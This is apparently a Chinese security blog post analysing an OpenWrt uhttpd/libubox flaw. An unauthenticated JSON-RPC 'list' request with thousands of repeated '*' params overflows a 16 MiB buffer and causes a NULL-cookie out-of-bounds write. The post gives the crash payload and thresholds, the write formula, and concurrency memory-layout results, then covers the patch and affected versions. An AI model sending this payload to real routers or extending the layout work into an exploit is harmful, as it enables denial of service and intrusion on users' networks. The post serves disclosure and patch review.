-<p>在 25.12.6 官方 rootfs 上实际请求了一遍：未登录发送  <code>POST /ubus</code> ， <code>params</code>  里放 3604 条  <code>&quot;*&quot;</code> ，uhttpd 直接触发 SIGSEGV、没有返回响应；改为 3603 条时仍能正常返回 13,622,978 字节。把 close 这一段摘到原版 libubox 的测试程序里单独运行后，还能看到三处公开分析里较少提及的细节：那 4 个字节的写入公式和具体数值、默认内存布局下第一次读取即崩溃的原因，以及  <code>buf-&gt;head</code>  被改歪之后每次 signature 迭代继续触发  <code>close(NULL)</code>  的放大过程（19 轮把长度从 48 翻到 11 MiB，第 20 轮因 24 位截断回卷，第 23 轮停在不动点）。</p>
-<a id="more"></a>
-<h2 id="3603-条正常返回3604-条直接崩溃"><a class="anchor" href="#3603-条正常返回3604-条直接崩溃">#</a> 3603 条正常返回，3604 条直接崩溃</h2>
-<p>实验环境直接使用 25.12.6 和 25.12.7 的 x86_64 官方 rootfs，在 chroot 中启动原包 uhttpd 与 ubusd，没有重新编译。这个 chroot 里的 ubusd 只注册了 9 个对象（file、iwinfo、luci、luci-rpc、network.rrdns、rc、rpc-sys、session、uci），对象数量不同，触发临界值也会跟着变化，后面会单独列出对比。</p>
-<table>
-<thead>
-<tr>
-<th>版本</th>
-<th>uhttpd 包版本</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>25.12.6</td>
-<td><code>2026.08.24~373145f7-r1</code></td>
-</tr>
-<tr>
-<td>25.12.7</td>
-<td><code>2026.11.05~93b05e0b-r3</code></td>
-</tr>
-</tbody>
-</table>
-<p>payload 就是一份最普通的 JSON-RPC：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;jsonrpc&quot;</span>:<span class="string">&quot;2.0&quot;</span>,<span class="attr">&quot;id&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;method&quot;</span>:<span class="string">&quot;list&quot;</span>,<span class="attr">&quot;params&quot;</span>:[<span class="string">&quot;*&quot;</span>,<span class="string">&quot;*&quot;</span>,<span class="string">&quot;...&quot;</span>]&#125;</span><br></pre></td></tr></table></figure>
-<p><code>&quot;*&quot;</code>  在 JSON 里占 4 个字节（引号、星号、引号、逗号）。25.12.6 上没有去重、也没有数量上限，每一条都会再走一遍  <code>ubus_lookup()</code> ，把整张对象签名表往同一个响应 buffer 里再叠一份：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">25.12.6（9 对象）  params 条数     结果</span><br><span class="line">          1                200, 3,816 B</span><br><span class="line">          3,603            200, 13,622,978 B      （JSON +3,781 B/条；内存 blob +4,656 B/条）</span><br><span class="line">          3,604            SIGSEGV，无响应            （请求体仅 14,467 B）</span><br><span class="line">25.12.7</span><br><span class="line">          512              200, 3,816 B            （同名 path 去重）</span><br><span class="line">          513 / 3,604      200, JSON-RPC -32602 Invalid parameters</span><br></pre></td></tr></table></figure>
-<p>14,467 字节的请求体在内存里撑出 16,776,648 字节的缓冲区，放大了约 1,160 倍。差别就在最后那一条：第 3604 次调用  <code>blobmsg_open_table()</code>  返回了 NULL。对照来看，使用合成对象表（每轮 48 B）的测试程序跑了 349,526 轮才顶到 16 MiB。轮数差两个数量级，是因为真实设备上的 signature 表大得多（每条  <code>&quot;*&quot;</code>  追加约 4.6 KB），背后走的是同一条路径。</p>
-<p>3,604 这个临界值只针对 9 对象精简环境。把另外两组镜像的结果放在一起看，规律很清楚：</p>
-<table>
-<thead>
-<tr>
-<th>环境</th>
-<th>单个  <code>&quot;*&quot;</code>  的 JSON 响应</th>
-<th>临界条数</th>
-<th>备注</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>25.12.6 chroot 精简（9 个对象）</td>
-<td>3,816 B</td>
-<td><strong>3,604</strong>（3,603 → 200、13,622,978 B）</td>
-<td>本节主环境</td>
-</tr>
-<tr>
-<td>24.10.8 官方镜像（默认配置）</td>
-<td>7,165 B / 条</td>
-<td><strong>1,893</strong>（1,892 → 13,556,215 B；复测 3/3 崩溃）</td>
-<td>24.10 分支无修复；请求体 9,522 B，远低于 64 KiB 上限</td>
-</tr>
-<tr>
-<td>25.12.6 qemu 完整镜像（29 对象 / 164 method）</td>
-<td>7,431 B（整包 7,465 B）</td>
-<td><strong>1,827</strong>（1,826 → 200、13,567,215 B；1,827 → 只回 24 B 框架  <code>&#123;&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1&#125;</code> ）</td>
-<td>默认镜像规格；1,828 / 1,830 / 1,900 / 2,500 同样只回 24 B；uhttpd 全程存活（pid 不变），dmesg segfault = 0</td>
-</tr>
-</tbody>
-</table>
-<p>9 对象和 28 对象两组崩溃点落在同一个位置：RIP 停在  <code>blob_len</code>  的 4 字节读指令，rdi 为  <code>buf − 0x01234567</code> ， <code>buflen</code>  顶到  <code>0x1000000</code> ，head 余量只剩几十到几百字节。29 对象那组在 1,827 条时进程没有崩溃（pid 不变，dmesg 无 segfault），只返回 24 B 的 JSON-RPC 外框  <code>&#123;&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1&#125;</code> ，result 整块缺失。是否崩溃取决于 16 MiB 耗尽时恰好走到哪一层  <code>blobmsg_open_table()</code> ：落在受  <code>if (!o) return;</code>  保护的外层，会直接返回空 result 框架；落在未检查返回值的内层  <code>t</code> ，才会走入  <code>close(NULL)</code> 。</p>
-<p>三档的触发临界值大致等于 16 MiB 除以单条  <code>&quot;*&quot;</code>  的内存 blob 增量：9 对象每条 4,656 B，对应 3,604 条；28 对象每条 8,867 B（JSON 7,165 的 1.2376 倍），对应 1,893 条；29 对象约 9,196 B / 条，对应 1,827 条。另外，procd 启动的 uhttpd 默认  <code>RLIMIT_CORE=0</code> ，想拿 core dump 需要先手动执行  <code>ulimit -c unlimited</code> 。</p>
-<p>在同一台镜像上改用短前缀  <code>s*</code> （匹配 service /session/system 3 个对象），单条增量变小，阈值随之抬高：7,400 条返回 13,453,235 B 正常响应；7,450 条返回 6,042,471 B；7,480 条返回 6,043,739 B；7,500 条返回 211 B；7,600 条返回 6,048,067 B；8,000 条返回 5,776,953 B。响应体已经残缺错乱，但 uhttpd 进程依然存活（pid 不变），dmesg 里也没有 segfault。这里只记录现象，未继续定位具体分支。</p>
-<h2 id="null-cookie-怎样变成越界指针"><a class="anchor" href="#null-cookie-怎样变成越界指针">#</a> NULL cookie 怎样变成越界指针</h2>
-<p>libubox 用一个  <code>unsigned long</code>  充当偏移 cookie：open 时算出偏移保存下来，close 时再还原成指针。其中  <code>BLOB_COOKIE</code>  为  <code>0x01234567</code> ，即 19,088,743。</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* libubox blob.c */</span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">define</span> BLOB_COOKIE        0x01234567</span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">define</span> BLOB_ATTR_LEN_MASK 0x00ffffff</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">static</span> <span class="keyword">inline</span> <span class="class"><span class="keyword">struct</span> <span class="title">blob_attr</span> *</span></span><br><span class="line"><span class="class"><span class="title">offset_to_attr</span>(<span class="title">struct</span> <span class="title">blob_buf</span> *<span class="title">buf</span>, <span class="title">int</span> <span class="title">offset</span>)</span></span><br><span class="line"><span class="class">&#123;</span></span><br><span class="line">    <span class="keyword">void</span> *ptr = (<span class="keyword">char</span> *)buf-&gt;buf + offset - BLOB_COOKIE;</span><br><span class="line">    <span class="keyword">return</span> ptr;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">void</span> <span class="title">blob_nest_end</span><span class="params">(struct blob_buf *buf, <span class="keyword">void</span> *cookie)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">blob_attr</span> *<span class="title">attr</span> = <span class="title">offset_to_attr</span>(<span class="title">buf</span>, (<span class="title">unsigned</span> <span class="title">long</span>) <span class="title">cookie</span>);</span></span><br><span class="line">    blob_set_raw_len(attr, blob_pad_len(attr) + blob_len(buf-&gt;head));</span><br><span class="line">    buf-&gt;head = attr;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>blobmsg_open_nested()</code>  在分配失败时返回的是  <code>NULL</code> ，不是偏移。 <code>uh_ubus_list_cb</code>  的内层循环没有检查  <code>t</code> ：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* uhttpd ubus.c (25.12.6) */</span></span><br><span class="line">blob_for_each_attr(sig, obj-&gt;signature, rem) &#123;</span><br><span class="line">    t = blobmsg_open_table(data-&gt;buf, blobmsg_name(sig));   <span class="comment">/* 可以是 NULL */</span></span><br><span class="line">    ...</span><br><span class="line">    blobmsg_close_table(data-&gt;buf, t);                      <span class="comment">/* → blob_nest_end(buf, 0) */</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>于是  <code>offset_to_attr(buf, 0)</code>  把  <code>attr</code>  算成  <code>buf-&gt;buf − 19,088,743</code> （18.20 MiB 之前），然后  <code>blob_set_raw_len</code>  对这个地址做 4 字节大端的读 - 改 - 写：高 8 位（extended 与 type）保留，低 24 位换成  <code>blob_pad_len(attr) + blob_len(buf-&gt;head)</code> 。最后  <code>buf-&gt;head = attr</code> 。整段逻辑就这些。</p>
-<h2 id="实际写入的-4-个字节"><a class="anchor" href="#实际写入的-4-个字节">#</a> 实际写入的 4 个字节</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059150914-8il15-fig1_memory_write.png" alt="close(NULL) 的写入位置与 4 字节语义：attr = buf-&gt;buf − 0x01234567，blob_set_raw_len 读改写大端 id_len" /></p>
-<p>为了把读到的旧 4 字节也变成已知值，测试程序把  <code>buf-&gt;buf</code>  放进一块 mmap 区域的中间，让  <code>buf-&gt;buf − 0x01234567</code>  正好指向一页可写内存。先在那里预置一个  <code>id_len</code> ，再调用  <code>blobmsg_close_table(buf, NULL)</code> ：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">BLOB_COOKIE         = 0x01234567 = 19,088,743 （18.20 MiB）</span><br><span class="line">BLOB_ATTR_LEN_MASK  = 0x00ffffff = 16,777,215 （24-bit 长度上限）</span><br><span class="line"></span><br><span class="line">预置 id_len = 0x80000010  →  blob_pad_len = 16，此时 blob_len(head) = 28</span><br><span class="line">写后 id_len = 0x8000002c  =  (16 + 28) &amp; 0xffffff，最高字节 0x80 原样保留</span><br></pre></td></tr></table></figure>
-<p>写值可以写成一条式子：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">新低 24 位 = ( blob_pad_len(读到的旧 id_len) + blob_len(buf-&gt;head) ) &amp; 0xFFFFFF</span><br></pre></td></tr></table></figure>
-<p>初次推导时容易把  <code>blob_pad_len(attr)</code>  和  <code>blob_len(head)</code>  弄反，写成  <code>(旧低 24 位 + pad_len(head)) &amp; 0xFFFFFF</code> ，但结果和运行现象对不上；上机测过 libubox 源码之后，上面这条式子才对得上。真实触发那一刻 head 的  <code>blob_len</code>  是 16,777,208，加上任意 pad 都会在  <code>&amp; 0xFFFFFF</code>  里回卷成很小的数。</p>
-<p>顺便验证了上限为何恰好停在 16,777,216： <code>blob_buffer_grow</code>  每次按 256 字节的倍数扩容， <code>blob_buf_grow</code>  在  <code>required &gt; BLOB_ATTR_LEN_MASK − buf-&gt;buflen</code>  时拒绝继续增长。256 的步长刚好把  <code>buflen</code>  推到  <code>0x1000000</code> ，下一步  <code>0xFFFFFF − 0x1000000</code>  成为负数，后续申请全部失败。此时独立测试程序里  <code>blobmsg_open_table()</code>  返回 NULL， <code>blob_pad_len(head)=16,777,212</code> 、 <code>blob_len(head)=16,777,208</code> ，与 25.12.6 的 core dump 一致。</p>
-<h2 id="默认内存布局下第一次读取就会段错误"><a class="anchor" href="#默认内存布局下第一次读取就会段错误">#</a> 默认内存布局下第一次读取就会段错误</h2>
-<p>在 glibc 和 musl 上分别跑了一遍：16 MiB 的 realloc 在两边都会走 mmap， <code>buf-&gt;buf − 0x01234567</code>  落在未映射的地址空洞里（ <code>mincore()</code>  返回 ENOMEM）。读取  <code>attr-&gt;id_len</code>  的第一条指令就会触发 SEGV。</p>
-<p>core dump 与测试程序的表现一致：RIP 停在 libubox 的  <code>mov (%rdi),%eax</code> （即内联进  <code>blob_nest_end</code>  的  <code>blob_pad_len</code>  读取），RDI 正好是  <code>buf-&gt;buf − 0x01234567</code> 。例如  <code>buf-&gt;buf = 0x7feb4a495810</code>  时， <code>rdi = 0x7feb492612a9</code> 。</p>
-<p>因此在未做内存布局干预的默认环境下，根本看不到读到的旧值或写回的新值，程序在第一次读时就终止了。部分转述说现场直接改写了堆上头部，实际情况是一次写都没有发生。前面的  <code>0x80000010 → 0x8000002c</code>  是在预映射了该页面的测试程序里测出的。</p>
-<h2 id="补齐缺页后观察到的真实写入值"><a class="anchor" href="#补齐缺页后观察到的真实写入值">#</a> 补齐缺页后观察到的真实写入值</h2>
-<p>为了在不修改二进制的前提下看到真实写回值，这里做了一个补页实验：通过  <code>LD_PRELOAD</code>  给 uhttpd 挂上 SIGSEGV handler，首次缺页时用  <code>mmap MAP_FIXED</code>  补上一块  <code>0x2000</code>  字节的零页，再把页面权限设为  <code>PROT_READ</code>  并置位  <code>EFLAGS.TF</code>  做单步捕获。结果在同一个 attr 地址、同一条指令（ <code>libubox+0x4a1c</code>  的  <code>mov %eax,(%rdi)</code> ，对应  <code>blob_set_raw_len</code> ）上一共记录到 13 次写入：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">0x234 → 0x24c → 0x238 → 0x24c → 0x264 → 0x250 → 0x264 → 0x284</span><br><span class="line">      → 0x268 → 0x284 → 0x29c → 0x288 → 0x29c</span><br><span class="line"></span><br><span class="line">首写 0x234 = pad(读到的 0) + head_len(564)</span><br><span class="line">终值 0x29c (668)；中间在 0x238~0x29c 之间上下振荡</span><br><span class="line">整条请求 200，响应 89 B（只剩 file 一个对象，响应已被污染），进程存活</span><br></pre></td></tr></table></figure>
-<p>初次读到的旧  <code>id_len</code>  为 0（pad 为 0），第一次写回值恰好等于当时 head 的  <code>blob_len</code> （564），与测试程序里的公式吻合。随后同一个位置又被  <code>blob_set_raw_len</code>  改写了 12 次：head 被移到  <code>fake+0x234</code>  后继续开表填字段，数值在  <code>0x238~0x29c</code>  之间来回波动，最后停在  <code>0x29c</code> 。补上缺页后请求没有崩溃，还返回了 200。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798060663456-at0tq-fig4_realwrite.png?v=2" alt="补页后 25.12.6 单步记录：同一位置被写 13 次，0x238~0x29c 之间振荡，最终停在 0x29c" /></p>
-<p>:::note info 补页实验说明<br />
-补页前， <code>0x80000010 → 0x8000002c</code>  仅在独立测试程序里验证过；补页后，在 25.12.6 运行中的 uhttpd 上也抓到了  <code>0x00000234</code>  这个写回值，两边符合同一个计算式： <code>(pad(旧 id_len) + blob_len(head)) &amp; 0xFFFFFF</code> 。<br />
-:::</p>
-<h2 id="后续循环如何触发-19-轮链式回写"><a class="anchor" href="#后续循环如何触发-19-轮链式回写">#</a> 后续循环如何触发 19 轮链式回写</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059155545-ckeuo-fig2_close_doubling.png" alt="19 轮链式回写：id_len 每轮约翻倍（log 标度），第 20 轮 24 位截断，第 23 轮停在不动点" /></p>
-<p><code>blob_nest_end</code>  最后一行把  <code>buf-&gt;head</code>  改成了这个假地址，而此时  <code>uh_ubus_list_cb</code>  的循环还没走完。下一个 signature method 再次调用  <code>blobmsg_open_table()</code>  时，算出的  <code>offset = attr_to_offset(buf, buf-&gt;head) = (fake − buf-&gt;buf) + BLOB_COOKIE = 0</code> ，返回值变成  <code>(void *)0</code> ，与分配失败时的  <code>NULL</code>  完全相同。调用方又拿到一个 NULL cookie，接着再执行一次  <code>blobmsg_close_table(buf, NULL)</code> 。</p>
-<p>从第二轮开始，读取的旧值就是上一轮刚写下的长度，形成递推：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">v(k+1) = 2·v(k) − 4</span><br><span class="line">v(k)   = 4 + (v(1) − 4)·2^(k−1)        （实测 v 都是 4 的倍数）</span><br></pre></td></tr></table></figure>
-<p>独立测试程序逐轮记录（初始 junk  <code>0x80000010</code> ， <code>head_len</code>  32）：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">k    id_len (hex)   blob_len(buf-&gt;head)   备注</span><br><span class="line">1    0x80000030             44</span><br><span class="line">2    0x8000005c             88</span><br><span class="line">3    0x800000b4            176</span><br><span class="line">...</span><br><span class="line">18   0x80580004      5,767,168</span><br><span class="line">19   0x80b00004     11,534,336    ← 峰值 11.0 MiB</span><br><span class="line">20   0x80600004      6,291,456    ← 低 24 位 &amp; 0xFFFFFF 截断回卷</span><br><span class="line">21   0x80c00004     12,582,912</span><br><span class="line">22   0x80800004      8,388,608</span><br><span class="line">23   0x80000004              0    ← 不动点，之后每轮写回同样 4 字节</span><br></pre></td></tr></table></figure>
-<p>影响也不限于这 4 个字节。 <code>blob_next(fake) = fake + blob_pad_len(v)</code>  会随着 v 不断前移，后面每个 signature 调用  <code>blobmsg_add_string()</code>  时都会把 fake 当成父节点，将字段名和字符串内容写进「18.2 MiB 之前 + 11 MiB」的区间里。只要那片地址已经映射，实际被覆盖的范围就不止 4 个字节。</p>
-<h2 id="多连接并发时的内存落点"><a class="anchor" href="#多连接并发时的内存落点">#</a> 多连接并发时的内存落点</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798059160125-lczpu-fig3_chain.png" alt="GHSA-788h-w5m4-j5xv 从一条 /ubus list 请求走到的四条实测链" /></p>
-<p>uhttpd 为每个客户端连接单独维护 blob buffer（ <code>cl-&gt;dispatch.ubus.buf</code> ）。在同一个进程里同时创建 3 个 16 MiB 的  <code>blob_buf</code> （模拟 3 条并发 list 连接），有 2 个的  <code>buf − 0x01234567</code>  刚好落进了另一条连接的 16 MiB 映射区域。由于偏移距离 19.09 MB 大于单块缓冲区的 16 MiB，单个连接无法覆盖到自己前面，但 mmap 分配的多个大块往往相邻，隔壁连接的缓冲区刚好可以接住这个落点。</p>
-<p>那块 16 MiB 缓冲区存放的正是客户端可控的响应内容，连  <code>attr-&gt;id_len</code>  的旧值也可以提前构造，相当于具备了一定的内存布局条件。</p>
-<p>在不同并发数下各重复 4 次的结果如下：N=2 时命中 1/2；N=3 四次分别为 2/3、2/3、1/3、2/3；N=8 四次均为 7/8。随并发数增加命中比例呈上升趋势，但重复次数较少，这里仅作现象记录。</p>
-<p>:::warning 边界说明<br />
-目前只验证到可复现的内存布局命中（单次 3 个  <code>blob_buf</code>  里命中 2 个），并未实现 RCE。进一步利用还取决于同进程多连接并发时序、mmap 地址排布，以及能否把这 4 字节写入衔接到其他敏感字段上。公开资料里也未见现成的 exploit。<br />
-:::</p>
-<h2 id="补丁改动与修后边界"><a class="anchor" href="#补丁改动与修后边界">#</a> 补丁改动与修后边界</h2>
-<p><code>93b05e0b</code>  在  <code>ubus.c</code>  里共修改了 16 个 hunk。与本次越界写直接相关的是  <code>uh_ubus_list_cb</code>  的三处：入口增加  <code>failed</code>  和 2 MiB 上限判断；内层  <code>t = blobmsg_open_table(...)</code>  后补上  <code>if (!t) &#123; data-&gt;failed = true; break; &#125;</code> ；函数末尾改为  <code>if (data-&gt;add_object &amp;&amp; o)</code> 。连同参数层的 512 条上限、path 去重和 batch 256 KiB 背压，全部改动整理如下：</p>
-<table>
-<thead>
-<tr>
-<th>hunk</th>
-<th>函数</th>
-<th>改动</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>@@-37</td>
-<td>头部</td>
-<td>新增 UH_UBUS_MAX_LIST_SIZE 2MiB / MAX_LIST_PATHS 512 / MAX_PENDING_WRITE 256KiB</td>
-</tr>
-<tr>
-<td>@@-74</td>
-<td>struct list_data</td>
-<td>加 bool failed</td>
-</tr>
-<tr>
-<td>@@-204</td>
-<td>uh_ubus_send_response</td>
-<td>format_json 为 NULL 时补发 -32603 对象（原来会发空 body / 悬空逗号）</td>
-</tr>
-<tr>
-<td>@@-240</td>
-<td>uh_ubus_json_rpc_error</td>
-<td>close 前 if (c)</td>
-</tr>
-<tr>
-<td>@@-308</td>
-<td>handle_get_list</td>
-<td>blob_buf_init (&amp;tmp) 失败 → 500</td>
-</tr>
-<tr>
-<td>@@-317</td>
-<td>handle_get_list</td>
-<td>data.failed → 500 &quot;Response Too Large&quot;；init/add_blob 校验</td>
-</tr>
-<tr>
-<td>@@-484</td>
-<td>request_cb(legacy)</td>
-<td>if (c) / if (r)</td>
-</tr>
-<tr>
-<td>@@-499</td>
-<td>request_cb(error)</td>
-<td>if (c)</td>
-</tr>
-<tr>
-<td>@@-507</td>
-<td>request_cb(result)</td>
-<td>if (r)</td>
-</tr>
-<tr>
-<td>@@-606</td>
-<td>list_cb 入口</td>
-<td>failed / 2MiB 提前返回；非 verbose add_string&lt;0 → failed</td>
-</tr>
-<tr>
-<td>@@-616</td>
-<td>list_cb 内层</td>
-<td>if (!t) { failed; break; }；!o → failed（原来是 return）</td>
-</tr>
-<tr>
-<td>@@-648</td>
-<td>list_cb 收尾</td>
-<td>if (data-&gt;add_object &amp;&amp; o)</td>
-</tr>
-<tr>
-<td>@@-671</td>
-<td>valid_list_params / send_list</td>
-<td>512 上限、path 去重 uh_ubus_list_path_seen、失败回 ERROR_INTERNAL、签名加 &amp;err</td>
-</tr>
-<tr>
-<td>@@-838</td>
-<td>handle_request_object</td>
-<td>list 分支改为传 &amp;err</td>
-</tr>
-<tr>
-<td>@@-858</td>
-<td>batch</td>
-<td>新增 uh_ubus_batch_stall_cb /uh_ubus_batch_write_cb</td>
-</tr>
-<tr>
-<td>@@-865</td>
-<td>next_batched_request</td>
-<td>&gt;256KiB 挂起（write_cb 恢复 + script_timeout 兜底断连）</td>
-</tr>
-</tbody>
-</table>
-<p>修复后的 list 请求按顺序经过两层检查：</p>
-<ol>
-<li>参数层  <code>uh_ubus_valid_list_params()</code>  在  <code>send_list</code>  最前面运行，此时尚未分配 blob：逐条检查  <code>BLOBMSG_TYPE_STRING</code>  与  <code>blobmsg_check_attr</code> ，若  <code>++count &gt; UH_UBUS_MAX_LIST_PATHS</code> （512）则整条请求返回  <code>-32602 Invalid parameters</code> 。计数发生在去重前，重复项也会占用名额。</li>
-<li>编码层  <code>uh_ubus_list_cb()</code>  入口在每个对象回调时触发：满足  <code>data-&gt;failed || blob_pad_len(buf-&gt;head) &gt; UH_UBUS_MAX_LIST_SIZE</code> （2 MiB）时置  <code>failed = true</code>  并提前返回；lookup 完成后  <code>send_list</code>  中断循环、调用  <code>blob_buf_free</code>  并返回  <code>-32603 Internal error</code> 。</li>
-</ol>
-<p>去重起到关键作用：同名 path 会被  <code>uh_ubus_list_path_seen()</code>  跳过（512 个  <code>&quot;*&quot;</code>  仅 lookup 1 次，响应 3,816 B）；不同 path 的  <code>ubus_lookup()</code>  按前缀匹配，只返回各自命中的对象，不会重复堆叠整张表。在 25.12.7 默认 9 对象表上，能命中对象的 path 穷举后只有 59 条（ <code>*</code>  + 9 个对象名 + 49 个前缀通配）：</p>
-<table>
-<thead>
-<tr>
-<th>25.12.7 params</th>
-<th>HTTP</th>
-<th>响应 B</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>[&quot;*&quot;]</code></td>
-<td>200</td>
-<td>3,816</td>
-<td>9 个对象全量</td>
-</tr>
-<tr>
-<td>59 条可命中 path（ <code>*</code>  + 9 名称 + 49 前缀通配）</td>
-<td>200</td>
-<td>25,885</td>
-<td>默认表最大</td>
-</tr>
-<tr>
-<td>上述 59 条 ×2（118 条）</td>
-<td>200</td>
-<td>25,885</td>
-<td>去重生效</td>
-</tr>
-<tr>
-<td><code>[&quot;*&quot;,&quot;zzz&quot;]</code></td>
-<td>200</td>
-<td>3,816</td>
-<td>无效 path 被跳过</td>
-</tr>
-<tr>
-<td><code>[&quot;zzz&quot;]</code></td>
-<td>200</td>
-<td>36</td>
-<td><code>&#123;&quot;result&quot;:&#123;&#125;&#125;</code></td>
-</tr>
-<tr>
-<td><code>[&quot;*&quot;]×512</code></td>
-<td>200</td>
-<td>3,816</td>
-<td>去重后 1 次 lookup</td>
-</tr>
-<tr>
-<td><code>[&quot;*&quot;]×513</code></td>
-<td>200</td>
-<td>79</td>
-<td><code>-32602 Invalid parameters</code></td>
-</tr>
-</tbody>
-</table>
-<p>因此在默认 9 对象表上，2 MiB 的上限很难先触及（25.9 KB 远小于 2 MiB），外部能碰到的边界是 512 条参数返回  <code>-32602</code> 。只有对象数量多得多的固件或自定义注册了大量 ubus 对象时，才可能先撞到 2 MiB 限制。</p>
-<p>另外复核了修复后的三处相邻代码：</p>
-<ul>
-<li><code>uh_ubus_json_rpc_error</code>  和  <code>uh_ubus_request_cb</code>  的 close 前都补上了  <code>if (c)</code>  /  <code>if (r)</code> 。 <code>json_rpc_error</code>  的输入仅含回显的 id 与固定字段，且 POST body 上限为 64 KiB，达不到 16 MiB。</li>
-<li>call 分支的  <code>uh_ubus_request_data_cb</code>  仍未检查  <code>blobmsg_add_blob()</code>  返回值，ubus 返回超过 16 MiB 时会被静默截断。不过其 close 已加  <code>if</code>  保护，构不成 NULL cookie 问题，加上 call 需要过 ACL，性质上属于静默截断。</li>
-<li>batch 的 256 KiB 背压只在元素之间检查，单个元素最多会先排队约 2 MiB 才挂起（单连接上界约 2.25 MiB）。遇到  <code>failed</code>  时会丢弃半成品并返回完整的  <code>-32603</code> ，不会输出残缺 JSON。timeout 对象在挂起与排空之间切换两套回调（ <code>uh_ubus_batch_stall_cb</code>  ↔  <code>uh_ubus_next_batched_request</code> ），暂未发现重入路径，后续可继续留意。</li>
-</ul>
-<h2 id="这个缺陷存在-13-年的原因"><a class="anchor" href="#这个缺陷存在-13-年的原因">#</a> 这个缺陷存在 13 年的原因</h2>
-<ul>
-<li>2013-06-04  <code>38aab519</code> （Jo-Philipp Wich，「ubus: implement list method to enumerate objects and signatures」）： <code>uh_ubus_list_cb</code>  初版就写成  <code>t = blobmsg_open_table(...); … blobmsg_close_table(buf, t);</code> ，没有检查  <code>t</code> 。</li>
-<li>2021-09-28  <code>51283f9</code> （「fix compiler uninitialized variable」）：为了消除 gcc  <code>-Werror=maybe-uninitialized</code>  告警，只给外层  <code>o</code>  加了  <code>if (!o) return;</code> ，内层  <code>t</code>  保持原样。这也是 13 年里唯一一次改动该函数，但当时的注意力只放在编译告警上。</li>
-<li>2026-10-10  <code>64dcf47</code> ：修复 GHSA-8m22-f4hp-hpp4 的越界读时，只要求 params 元素必须为字符串，没有限制数量或去重。</li>
-<li>2026-11-05  <code>93b05e0b</code> ：合入本次修复；12-13 公开 GHSA；12-21 随 25.12.7 发布。</li>
-</ul>
-<p>libubox 这套接口的错误处理非常隐蔽： <code>blobmsg_open_*</code>  失败只返回  <code>NULL</code> ，不打印日志也不触发断言； <code>blobmsg_add_*</code>  会返回负值，但周边代码很少检查。常规路由器的 list 响应只有几 KB，离 24 位长度上限（16 MiB）差距很大，直到重复 path 放大的组合被提出来，问题才暴露。</p>
-<h2 id="影响范围与版本检查"><a class="anchor" href="#影响范围与版本检查">#</a> 影响范围与版本检查</h2>
-<p>所有带  <code>uhttpd-mod-ubus</code>  的 OpenWrt 都受影响（代码自 2013 年）：</p>
-<ul>
-<li>25.12.7 起修复：uhttpd ≥  <code>2026.11.05~93b05e0b</code></li>
-<li>24.10 分支没有修：24.10.8 还是 uhttpd 2025.07.06，且 24.10 已 EOL，24.10.9 官方明确说不会修全</li>
-<li>23.05 及更早已 EOL，等于永久 day-0</li>
-<li>默认防火墙挡 WAN；攻击面是 LAN，或任何被放行到 web 端口的网段（guest WiFi、IoT 段）</li>
-<li>没装  <code>uhttpd-mod-ubus</code>  的设备不受影响</li>
-<li>目前仍无 CVE 编号，按 CVE 匹配的扫描器会漏</li>
-</ul>
-<figure class="highlight sh"><table><tr><td class="code"><pre><span class="line">opkg list-installed | grep uhttpd        <span class="comment"># 25.12 用 apk list -I | grep uhttpd</span></span><br><span class="line"><span class="comment"># 低于 2026.11.05~93b05e0b 的都在影响面内</span></span><br></pre></td></tr></table></figure>
-<h2 id="时间线"><a class="anchor" href="#时间线">#</a> 时间线</h2>
-<table>
-<thead>
-<tr>
-<th>日期</th>
-<th>事件</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>2013-06-04</td>
-<td><code>38aab519</code>  引入  <code>uh_ubus_list_cb</code>  的不检查 close</td>
-</tr>
-<tr>
-<td>2021-09-28</td>
-<td><code>51283f9</code>  只给外层  <code>o</code>  补了  <code>if (!o)</code></td>
-</tr>
-<tr>
-<td>2026-10-10</td>
-<td><code>64dcf47</code>  params 必须 string（GHSA-8m22-f4hp-hpp4）</td>
-</tr>
-<tr>
-<td>2026-11-05</td>
-<td><code>93b05e0b</code>  修复</td>
-</tr>
-<tr>
-<td>2026-12-13</td>
-<td>GHSA-788h-w5m4-j5xv 公开</td>
-</tr>
-<tr>
-<td>2026-12-21</td>
-<td>25.12.7 发布（uhttpd 2026.11.05~93b05e0b-r3）</td>
-</tr>
-<tr>
-<td>2026-12-24</td>
-<td>完成 25.12.6 / 25.12.7 环境复现与 libubox 独立测试</td>
-</tr>
-</tbody>
-</table>
-<h2 id="参考"><a class="anchor" href="#参考">#</a> 参考</h2>
-<ul>
